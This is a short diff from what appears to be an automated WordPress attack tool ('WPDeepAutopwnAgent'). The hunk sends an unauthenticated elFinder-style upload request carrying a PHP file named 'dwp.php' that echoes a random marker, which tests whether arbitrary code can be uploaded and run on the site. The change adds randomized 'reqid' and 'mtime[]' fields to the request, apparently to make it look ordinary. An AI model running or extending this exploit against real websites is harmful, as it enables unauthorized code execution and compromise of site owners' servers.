@@ -50,7 +50,7 @@ class WPDeepAutopwnAgent(Agent):
             if not r or r.status_code != 200: return
             marker = "dwp" + str(random.randint(100000, 999999))
             php = "<?php echo '%s'; ?>" % marker
-            rr = http.request(url, "POST", data={"cmd": "upload", "target": "l1_Lw"},
+            rr = http.request(url, "POST", data={"cmd": "upload", "target": "l1_Lw", "reqid": str(random.randint(1000000000, 9999999999)), "mtime[]": str(random.randint(1700000000, 1760000000))},
                               files={"upload[]": ("dwp.php", php, "application/x-php")},
                               timeout=20, allow_redirects=False)
             if rr and rr.text:
